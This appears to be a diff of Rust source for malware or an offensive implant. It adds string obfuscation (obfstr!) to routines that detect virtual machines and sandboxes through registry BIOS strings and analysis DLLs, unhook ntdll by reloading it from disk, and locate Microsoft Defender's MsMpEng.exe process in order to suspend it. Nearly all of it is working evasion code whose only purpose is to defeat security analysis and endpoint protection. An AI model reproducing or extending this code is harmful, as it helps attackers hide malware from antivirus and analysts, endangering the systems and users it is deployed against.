@@ -126,7 +126,7 @@ fn hw_breakpoints_present() -> bool {
 
 fn vm_signature() -> bool {
     unsafe {
-        let sub = CString::new("HARDWARE\\DESCRIPTION\\System\\BIOS").unwrap();
+        let sub = CString::new(obfstr!("HARDWARE\\DESCRIPTION\\System\\BIOS")).unwrap();
         let mut hkey = windows::Win32::System::Registry::HKEY::default();
         if RegOpenKeyExA(HKEY_LOCAL_MACHINE, PCSTR(sub.as_ptr() as *const u8), 0, KEY_READ, &mut hkey).is_err() {
             return false;
@@ -137,7 +137,7 @@ fn vm_signature() -> bool {
             let mut len = buf.len() as u32;
             let _ = RegQueryValueExA(hkey, PCSTR(name.as_ptr() as *const u8), None, None, Some(buf.as_mut_ptr()), Some(&mut len));
             let s = String::from_utf8_lossy(&buf[..len as usize]).to_lowercase();
-            for sig in ["vmware", "qemu", "xen", "virtualbox", "hyper-v"] {
+            for sig in [obfstr!("vmware"), obfstr!("qemu"), obfstr!("xen"), obfstr!("virtualbox"), obfstr!("hyper-v")] {
                 if s.contains(sig) {
                     let _ = RegCloseKey(hkey);
                     return true;
@@ -146,7 +146,7 @@ fn vm_signature() -> bool {
         }
         let _ = RegCloseKey(hkey);
     }
-    for dll in ["sbiedll.dll", "dbghelp.dll", "api_log.dll", "vboxhook.dll"] {
+    for dll in [obfstr!("sbiedll.dll"), obfstr!("dbghelp.dll"), obfstr!("api_log.dll"), obfstr!("vboxhook.dll")] {
         let c = CString::new(dll).unwrap();
         unsafe {
             if let Ok(h) = GetModuleHandleA(PCSTR(c.as_ptr() as *const u8)) {
@@ -216,7 +216,7 @@ pub unsafe fn unhook_ntdll() {
         Err(_) => return,
     };
 
-    let buf = match std::fs::read("C:\\Windows\\System32\\ntdll.dll") {
+    let buf = match std::fs::read(obfstr!("C:\\Windows\\System32\\ntdll.dll")) {
         Ok(b) => b,
         Err(_) => return,
     };
@@ -272,7 +272,7 @@ pub fn suspend_defender_engine() {
                 .take_while(|&&c| c != 0)
                 .map(|&c| char::from_u32(c as u32).unwrap_or(' '))
                 .collect();
-            if name.eq_ignore_ascii_case("MsMpEng.exe") {
+            if name.eq_ignore_ascii_case(obfstr!("MsMpEng.exe")) {
                 target_pid = pe.th32ProcessID;
                 break;
             }
